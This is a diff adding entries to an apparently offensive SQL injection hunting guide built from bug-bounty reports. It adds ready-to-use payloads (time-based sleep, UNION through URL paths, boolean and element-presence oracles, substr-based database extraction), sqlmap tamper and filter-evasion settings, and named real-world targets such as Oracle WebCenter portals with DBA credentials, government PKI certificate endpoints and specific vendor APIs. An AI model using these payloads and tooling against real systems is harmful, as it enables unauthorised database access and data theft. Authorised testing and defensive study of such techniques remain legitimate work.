@@ -85,6 +85,13 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
 - **WordPress shortcode-content vectors** — unauth `admin-ajax.php` preview params (`action=frm_forms_preview&after_html=...`) render user-supplied **shortcode content** whose `order=...`/`limit=...` attributes feed ORDER BY/LIMIT SQL (Formidable Pro). Treat `before_html`/`after_html`/shortcode-rendering params as SQLi conduits.
 - **Installer / database-config fields** — the app's own setup wizard (`Database name`/`host`/`prefix` inputs) splices config into raw SQL at install time (ImpressCMS). The surface is reachable pre-auth and often re-runnable after deploy.
 - **`queryRaw`/ORM-raw error signature** — a 500 body `"code":"P2010"` + `Invalid prisma.queryRaw() invocation` + `Raw query failed. Code: 1105. Message: XPATH syntax error` identifies the sink AND the DB (1105 = MySQL) in one error. Hunt for this signature in `Prisma`, not just the sink names.
+- **Oracle WebCenter `.portal` pages** — `GET /.../MSI.portal?_nfpb=true&_pageLabel=msi_portal_page_61#query` with hidden `MSI_*` form params (`MSI_queryType`, `MSI_additionalFilterType1/2`, `MSI_generalFilterType/Value`, `MSI_outputOptionType1/2`), all defaulting to `-999`. `_nfpb=true&_pageLabel=` is the URL marker; the `MSI_*` params run time-based blind on Oracle 11g with **DBA credentials** (Informatica/DoD fleet). Default sqlmap misses it — needs `--risk 2 --level 3 --tamper=space2comment,randomcase,between` (#674838, #692326).
+- **PKI/OCSP certificate-status endpoints** — certificate-status handlers (`/home/server-ocsp/...`) accept the cert serial/status in the URI **path** and splice it into the status DB lookup (MySQL time-based via `'XOR(if(now()=sysdate(),sleep(N),0))XOR'Z` in the path segment). Government/enterprise PKI infra is in-scope, high-impact, and absent from standard surface lists (#3234050).
+- **ColdFusion `.cfm` counter/statistics pages** — `GET /public/saveCount.cfm?countID=4` (ColdFusion/MSSQL 2008 R2) — "save a count / record a view" stat endpoints are numeric-by-contract but spliced raw into UPDATE/INSERT counters (#390879).
+- **Agent-management / device-admin APIs** — `GET /api/agent_manager/v2/unit_configurations?name=...&tenant_id=...&unit=...` (Acronis cloud): `name`/`tenant_id`/`unit` params feed an error-based `extractvalue` sink. Agent/unit-management REST families are a repeat surface (#962889).
+- **Numeric path-segment boolean row-presence oracle** — on JSON APIs, `.../number_trips/1/999%20or%201=1--` returns a random JSON row while `or 1=2--` returns empty — the boolean is keyed on *row presence* in the response JSON, not page text or timing (inDrive, Postgres) (#2051931).
+- **Path-segment UNION rendered on-page** — `GET /commenthistory/123 %20union%20select 1,2,@@VERSION#` — a UNION through a URL **path id** whose output renders into the page body; version comments and `#` work in path context (#1046084).
+- **Nested JSON-body filter keys** — `POST {"filters":{"name":"..."}}` — JSON-body object keys (`filters.name`) need sqlmap `-p 'filters.name'` targeting (the fully-qualified JSON path), same class as PHP `data[account][id]` array names (Oracle, #3257171).
 
 ---
 
@@ -280,6 +287,17 @@ curl -H "Cookie: lang=en'" https://target/
 curl -H "X-Forwarded-For: '" https://target/
 ```
 
+*Delay-multiplier oracle* — a live-evaluation fingerprint distinct from plain `sleep(N)`: the response delay is an **exact integer multiple of `SLEEP(N)`** because the vulnerable query re-executes N times per request (per-row loop). `sleep(1)→5s`, `sleep(2)→10s`, `sleep(5)→25s` proves the injection is inside a re-executed row loop — a proportional signal, not just presence/absence (#488795):
+```sql
+doc_id=1 AND (SELECT * FROM (SELECT(SLEEP(1)))WUeh)   -- 5s, not 1s
+```
+
+*Form-element-presence boolean oracle* — when no error/timing channel exists, key the boolean on whether a pre-filled `<input ... value='...'>` (or known page element) is present/absent in the body: TRUE → field rendered with a DB-derived `value=`, FALSE → element absent. Companion trick: use `+++` (plus signs) as spaces in the query string when literal spaces are stripped (#648346):
+```sql
+personnel.php?content=profile&rcnum=rc12346'+++and+(select++substr(database(),1,1)++=++'c')+and+'1'='1    -- TRUE → value= present
+-- \+ 'order by 49--  (column count), DB len 39 via substr + element-presence
+```
+
 *Oracle-specific blind oracles* (when classic error strings don't apply):
 ```sql
 -- division-by-zero oracle (avoids forbidden = ; < > | chars)
@@ -298,6 +316,8 @@ curl -H "X-Forwarded-For: '" https://target/
 -- Oracle quote-parity oracle (non-destructive proof, no sleep needed):
 app_id='   → ORA-01756: quoted string not properly terminated
 app_id=''  → ORA-01722: invalid number   (odd/even apostrophe parity)
+-- Oracle login-form fingerprint: '; -- in a username → ORA-00933: SQL command not properly ended
+--   (login error-string family signal, alongside 01756/01722/XPATH/updatexml) (#447742)
 -- Oracle heavy-query time oracle (no error channel): cartesian cross-join forces work
 ' AND 4917=(SELECT COUNT(*) FROM ALL_USERS T1,ALL_USERS T2,ALL_USERS T3,ALL_USERS T4,ALL_USERS T5)--
 -- Oracle error-based hash oracle: DBMS_UTILITY.SQLID_TO_SQLHASH reflects in error
@@ -312,6 +332,8 @@ usr='/**/or/**/lastName!='
 -- column-validity status oracle: 302 (valid column) vs 500 (invalid column name) — differential keyed on column-name validity, not content
 IN (select CASE WHEN (SELECT count(*) FROM accounts)=N THEN 'a' ELSE <badcol> END)
 -- generic path-segment quote-parity (no reflection needed): '/x' → 500 vs '/x" ' → 404
+-- when '>' AND 'BETWEEN' are both filtered, retrieve via IN() membership instead of range comparison
+--   (ghauri auto-falls back to IN()-list retrieval once > / BETWEEN die) (#3234050)
 ```
 *Out-of-band exfiltration (blind with no visible oracle):*
 ```sql
@@ -413,7 +435,7 @@ model.getAll(["ckey","cvalue from test where 1=0 union all select 0,'sqli','sqli
 
 16. **Third-party and supply-chain sinks** — analytics beacons (agilecrm `addstats`), WordPress/CMS plugins, and npm libraries that build SQL via string concat (`query-mysql`, `sql`, `typeorm` escape short-circuits, `untitled-model`) ship injectable queries into every app that uses them.
 
-17. **Framework-specific escaping gaps** — two concrete mechanisms: WordPress `$wpdb->prepare()` treats an array first-arg as the args list (bypassing the rest) and its `%s` auto-quoting is naive when the quoted value is user-controlled mid-query (bbpress anonymous posting, WP core `delete_metadata`); and PHP `addslashes()` escapes `' " \ NUL` but **not backtick** — so `\`vuln\`` survives and runs as a MySQL identifier/backtick-query (ImpressCMS installer `Database name` field → stacked `create database`). Audit the framework's actual escaping surface, not its docs.
+17. **Framework-specific escaping gaps** — three concrete mechanisms: WordPress `$wpdb->prepare()` treats an array first-arg as the args list (bypassing the rest) and its `%s` auto-quoting is naive when the quoted value is user-controlled mid-query (bbpress anonymous posting, WP core `delete_metadata`); PHP `addslashes()` escapes `' " \ NUL` but **not backtick** — so a backtick-wrapped value survives and runs as a MySQL identifier/backtick-query (ImpressCMS installer `Database name` field → stacked `create database`); and WP `sanitize_text_field()`/`wp_unslash()` are **sanitizers, not SQL escapers** — they strip tags/newlines but preserve `' ) + - --`, so a "sanitized" `coupon_codes` param still fires `')+union+select+1,sleep(10)--+-` (WooCommerce wc-reports). Audit the framework's actual escaping surface, not its docs.
 
 18. **Whitespace-tokenizing search backends** — a search that splits terms on whitespace forces comment-whitespace payloads to stay one token: `/**/AND/**/'1%'='1` vs `/**/AND/**/'1%'='0` → results present vs absent; the `%` inside the literal doubles as a LIKE wildcard (HackerOne CVE Discovery Search). Presence/absence of results is the oracle.
 
@@ -507,6 +529,8 @@ alice' && 1 ; && IFNULL(1,0) || 1<=>0--
 - MSSQL `|` (bitwise OR) + `@@GLOBALVAR` fingerprint bypasses `OR 1=1` rules: `Customwho=31002/**/|/**/@@LANGID`.
 
 *Dialect fingerprinting before exploitation:* choose the encoding each DBMS requires and see which errors — Oracle `||`+`CHR()`, MySQL `CHAR()`, MSSQL `+` (Starbucks format-path ORDER BY case).
+
+*Oracle WebCenter / enterprise-portal tooling:* default sqlmap fails to detect the injection inside `.portal` `MSI_*` params — use `--risk 2 --level 3 --tamper=space2comment,randomcase,between`, and add `--no-cast`/`--hex` when Oracle's CAST() casts are tripped (#692326).
 
 *Origin-IP / host-header bypass:* WAF protections (Cloudflare) are irrelevant when you hit the real origin directly — hunt origin IPs via DNS history, certs, censys, then swap `Host:` headers to reach virtual-host-only DB admin consoles (PgHero, Grafana).
 
@@ -764,6 +788,28 @@ The following real, verified bug-bounty / CVE / coordinated-disclosure cases ext
     - Subclass: JS-ORM escape short-circuits (three distinct primitives)
     - Payload: `model.getAll(["ckey","cvalue from test where 1=0 union all select 0,'sqli','sqli'#"])` (fields.join splice); `{name: () => "-1 or firstName=0x..."}` (TypeORM ≤0.2.14 invokes function-valued params unescaped); `'Oranges","0",...")'+',(123,"Oranges",...)'.repeat(10)+'#'` (multi-row INSERT VALUES continuation / ballot-stuffing)
     - Lesson: JS ORMs have more escape surface than object keys — function-callback params, column-list joins, and VALUES continuations all short-circuit. Year: 2018.
+
+**Coverage — additional corpus reports (technique already distilled above; cited for completeness, H1 #ID only):**
+
+*Canonical login-form time-based blind (`0'XOR(...)XOR'Z` / `'+(select*from(select(sleep(N)))a)+'` / subquery-wrapper)* — #1015406, #1018621, #1069531, #1069561, #1102591, #1224660, #1250293, #1262757, #1436751, #144359, #1627970, #186367, #198292, #23014, #232378, #2597543, #269279, #269347, #2958619, #3006666, #348047, #360539, #419017, #484801, #489483, #491191, #507222, #577612, #59664, #648346, #723044, #761304, #761382, #771215, #865436, #876800, #924855, #3078856, #3127198, #313037, #319458, #374748, #2312334, #1627995, #1034625.
+
+*Referer/User-Agent/header-persisted sink (Acronis `?alert=`/`log`, GDPR/mail, logging)* — #1018621, #1039315, #1109311, #1390331, #1489744, #179920, #1893800, #211988, #277380, #310280, #374027, #384397, #381758, #3127152, #3127562, #433792, #838855, #115304.
+
+*Encoded/transported param (intensedebate JSON `data.params.acctid`, XML, base64)* — #1042746, #1044698, #1046084, #1069561, #1130721, #1250293, #1626198, #1626226, #2051931, #3257171, #962889.
+
+*ORDER BY / pagination / sort-direction (`.limit`, `reorder`, OFFSET row-shift)* — #1015406, #1109311, #1125752, #117073, #1878584, #2737595, #2759243, #311244, #319465, #3234050, #447742, #674838, #692326, #761304, #923020, #865436, #310031.
+
+*Framework escaping / WP plugin gaps (`$wpdb->prepare`, `sanitize_text_field`, addslashes-backtick)* — #1081145, #131047, #1628408, #1723896, #2020429, #2588426, #2599826, #2633959, #28449, #28450, #3198980, #374748, #390879, #447742, #31756, #3395221, #38778.
+
+*DWR / .asmx / ASP.NET / classic ASP charsets* — #117073, #433792, #488795, #519631, #59664, #648346, #761382.
+
+*Oracle (APEX/quote-parity/WebCenter `MSI_*`/extractvalue/updatexml)* — #674838, #692326, #447742, #519631, #962889, #1489744.
+
+*NoSQLi / ORM-raw-error (P2010/XPATH signature, JsonField)* — #1626226, #3292573, #3335709, #3417967, #3006666.
+
+*Path-segment / numeric-id sinks (bare sleep-append, boolean row-presence, OCSP)* — #1046084, #2051931, #3234050, #1125752, #2588426.
+
+*(non-finding / advisory-opaque, no migratable payload)* — #131047 (filter-check only), #28449/#28450 (Rails advisory dup, no payload), #269347 (informational).
 
 ---
 
